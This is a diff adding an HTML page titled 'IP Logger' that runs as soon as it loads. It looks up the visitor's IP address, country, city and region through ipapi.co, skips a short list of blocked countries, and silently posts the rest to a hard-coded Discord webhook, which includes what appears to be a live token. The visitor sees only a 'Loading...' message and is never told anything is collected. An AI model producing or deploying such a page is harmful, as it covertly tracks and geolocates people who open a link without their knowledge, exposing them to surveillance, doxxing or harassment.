@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>IP Logger</title>
+    <style>
+        body {
+            background-color: #1a1a1a;
+            color: white;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        #status {
+            font-size: 24px;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <div id="status">Loading...</div>
+
+    <script>
+        // Webhook URL
+        const webhookUrl = "https://discord.com/api/webhooks/1587903090202509496/JLTWxkDp_UXzRHNObHNx2SIz7dQauxhcWUuCkfG5tknysgD6HED4dI2iTw31d1R5MqPq";
+
+        // Blacklisted countries
+        const blacklistedCountries = ["CA", "TR", "US", "EG"];
+
+        fetch('https://ipapi.co/json/')
+            .then(response => response.json())
+            .then(data => {
+                const country = data.country_code;
+                
+                if (blacklistedCountries.includes(country)) {
+                    document.getElementById("status").innerText = "Country Blocked (" + country + ")";
+                    return;
+                }
+
+                // Prepare message with City
+                const message = `📍 **IP Log**\n\n🌐 **IP:** ${data.ip}\n🌍 **Country:** ${data.country_name} (${country})\n🏙️ **City:** ${data.city}\n🗺️ **Region:** ${data.region}`;
+
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ content: message })
+                }).then(() => {
+                    document.getElementById("status").innerText = "Logged!";
+                }).catch(err => {
+                    document.getElementById("status").innerText = "Error";
+                    console.error(err);
+                });
+            })
+            .catch(error => {
+                document.getElementById("status").innerText = "Connection Error";
+                console.error(error);
+            });
+    </script>
+</body>
+</html>
